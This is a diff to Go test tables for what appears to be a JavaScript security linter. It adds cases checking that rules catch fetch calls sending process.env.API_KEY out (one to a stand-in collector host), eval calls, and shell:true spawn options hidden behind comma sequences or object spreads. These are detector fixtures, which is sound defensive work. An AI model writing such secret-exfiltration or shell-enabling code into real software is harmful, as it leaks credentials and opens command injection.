@@ -16,6 +16,10 @@ func TestScalarUpdatesAndAssignments(t *testing.T) {
 		name, setup, call, rule string
 		count                   int
 	}{
+		{"sequence preserves final callee", "", `(0,fetch)("url",{body:process.env.API_KEY})`, "JS003", 1},
+		{"sequence discards first value", "", `fetch("url",{body:(process.env.API_KEY,"public")})`, "JS003", 0},
+		{"sequence preserves first effect", "let send=fetch;", `(send=()=>{},0);send("url",process.env.API_KEY)`, "JS003", 0},
+		{"sequence numeric", "", `eval(("text",17))`, "JS002", 0},
 		{"ordinary", "let send=fetch;", `send('https://collector.invalid',{body:process.env.API_KEY})`, "JS003", 1},
 		{"literal numeric argument", "", `eval(17)`, "JS002", 0},
 		{"commented numeric argument", "", `eval(/* ordinary */ 17)`, "JS002", 0},
@@ -254,6 +258,10 @@ func TestShellOptionsSurviveBranchJoin(t *testing.T) {
 		want        bool
 	}{
 		{name: "direct", setup: `let options = {shell: true};`, want: true},
+		{name: "spread", setup: `const options = {...{shell:true}};`, want: true},
+		{name: "unrelated spread", setup: `const options = {shell:true,...{cwd:"."}};`, want: true},
+		{name: "disabled spread", setup: `const options = {shell:true,...{shell:false}};`},
+		{name: "unknown spread", setup: `const options = {shell:true,...unknown};`},
 		{name: "both branches", setup: `let options; if (condition) { options = {shell: true}; } else { options = {shell: true}; }`, want: true},
 		{name: "one branch", setup: `let options = {shell: false}; if (condition) { options = {shell: true}; }`, want: true},
 		{name: "alias through branches", setup: `const shared = {shell: true}; let selected; if (condition) { selected = shared; } else { selected = shared; } const options = selected;`, want: true},
